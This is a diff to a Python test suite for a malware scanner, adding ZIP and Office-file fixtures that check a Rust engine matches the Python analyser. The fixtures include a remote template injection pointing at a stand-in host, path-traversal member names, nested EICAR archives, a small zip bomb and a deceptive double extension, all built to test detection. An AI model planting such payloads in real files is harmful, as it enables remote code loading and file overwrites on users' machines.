@@ -61,7 +61,7 @@ def test_same_results_as_python(home, tmp_path):
     hy = rust_engine.HybridScan(wg=WG, scanner=sc)
     rs = sorted(key(f) for f in hy.run([data]))
     assert rs == py
-    assert hy.deep == 2        # PE and ZIP went to Python (ELF is analysed in Rust)
+    assert hy.deep == 1        # the PE went to Python (ELF and ZIP are analysed in Rust)
     assert hy.errors == []
     assert any(v == "malicious" for _, _, v, *_ in rs)
 
@@ -191,3 +191,88 @@ def test_elf_analysis_same_as_python(home, tmp_path):
                  "Persistence paths", "TracerPid", "Imports ptrace", "LD_PRELOAD hook",
                  "Reverse shell pattern", "process-monitoring tools", "Malformed ELF"):
         assert want in reasons, want
+
+
+def _zip(members, comp=None, comment=b""):
+    import io
+    import zipfile
+    b = io.BytesIO()
+    with zipfile.ZipFile(b, "w", zipfile.ZIP_DEFLATED if comp is None else comp) as zf:
+        zf.comment = comment
+        for name, data in members:
+            zf.writestr(name, data)
+    return b.getvalue()
+
+
+def zip_samples() -> dict[str, bytes]:
+    import zipfile
+    ct = b"<Types/>"
+    rels = (b'<Relationship Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/'
+            b'attachedTemplate" Target="https://evil.example/t.dotm" TargetMode="External"/>')
+    eicar_zip = _zip([("eicar.com", EICAR), ("readme.txt", b"x")])
+    enc = bytearray(_zip([("secret.txt", b"x"), ("ok.txt", b"y")]))
+    cd = enc.find(b"PK\x01\x02")
+    enc[cd + 8] |= 1                                       # zipfile clears the flag when it writes
+    bad_crc = bytearray(_zip([("a.txt", b"hello world " * 50)]))
+    bad_crc[40] ^= 0x10                                    # inside the deflate data
+    s = {
+        "plain.zip": _zip([("a.txt", b"hello"), ("b.js", b"eval(x)")]),
+        "stored.zip": _zip([("a.txt", b"hello" * 100), ("dir/", b"")], zipfile.ZIP_STORED),
+        "eicar.zip": eicar_zip,
+        "double.zip": _zip([("invoice.pdf.exe", b"plain text")]),
+        "elf.zip": _zip([("bin/miner", ELF_SAMPLES["miner"])]),
+        "nested.zip": _zip([("inner.zip", eicar_zip)]),
+        "deep.zip": _zip([("l1.zip", _zip([("l2.zip", _zip([("l3.zip", _zip([("e.com", EICAR)]))]))]))]),
+        "template.docx": _zip([("[Content_Types].xml", ct), ("word/_rels/settings.xml.rels", rels)]),
+        "macrosheet.xlsx": _zip([("[Content_Types].xml", ct), ("xl/macrosheets/s.xml", b"<x/>")]),
+        "traversal.zip": _zip([("../../etc/x", b"a"), ("/abs/y", b"b")]),
+        "encrypted.zip": bytes(enc),
+        "bomb.zip": _zip([("zeros.bin", b"\0" * (3 << 20))]),
+        "names.zip": _zip([("Rechnung_März_✓.txt", b"x"), (zipfile.ZipInfo("caf\xe9.txt"), b"y")]),
+        "comment.zip": _zip([("a.txt", b"x")], comment=b"comment PK"),
+        "prepended.zip": b"#!/bin/sh\nexit 0\n" + eicar_zip,
+        "bad_crc.zip": bytes(bad_crc),
+        "truncated.zip": eicar_zip[:-30],
+        "short.zip": b"PK\x03\x04abc",
+    }
+    return s
+
+
+@needs_wg
+def test_zip_analysis_same_as_python(home, tmp_path):
+    """ZIP and OOXML files are analysed in Rust (members too) with the same results."""
+    data = tmp_path / "zip"
+    data.mkdir()
+    samples = zip_samples()
+    for name, blob in samples.items():
+        (data / name).write_bytes(blob)
+    sc = Scanner()
+    py = {Path(f.path).name: f for f in sc.scan(data)}
+    hy = rust_engine.HybridScan(wg=WG, scanner=sc)
+    rs = {Path(f.path).name: f for f in hy.run([data])}
+    assert hy.deep == 0                                    # nothing was left to Python
+    assert rs.keys() == py.keys() == samples.keys()
+    for name in py:
+        a, b = py[name], rs[name]
+        assert (a.score, a.verdict, a.reasons, a.details) == (b.score, b.verdict, b.reasons, b.details), name
+    reasons = " ".join(r for f in rs.values() for r in f.reasons)
+    for want in ("nested.zip!inner.zip!eicar.com", "Remote template injection", "Excel 4.0 macro sheet",
+                 "path traversal", "encrypted member", "Possible zip bomb", "Deceptive double extension",
+                 "elf.zip!bin/miner"):
+        assert want in reasons, want
+
+
+@needs_wg
+def test_zip_parts_not_in_rust_go_to_python(home, tmp_path):
+    import zipfile
+    data = tmp_path / "zip"
+    data.mkdir()
+    (data / "vba.docm").write_bytes(_zip([("[Content_Types].xml", b"<T/>"), ("word/vbaProject.bin", b"x")]))
+    (data / "bz2.zip").write_bytes(_zip([("e.com", EICAR)], zipfile.ZIP_BZIP2))
+    (data / "pe.zip").write_bytes(_zip([("a.exe", build_pe([(".text", 0x60000020, b"\x90" * 600)]))]))
+    sc = Scanner()
+    py = {Path(f.path).name: key(f)[2:] for f in sc.scan(data)}
+    hy = rust_engine.HybridScan(wg=WG, scanner=sc)
+    rs = {Path(f.path).name: key(f)[2:] for f in hy.run([data])}
+    assert hy.deep == 3
+    assert rs == py
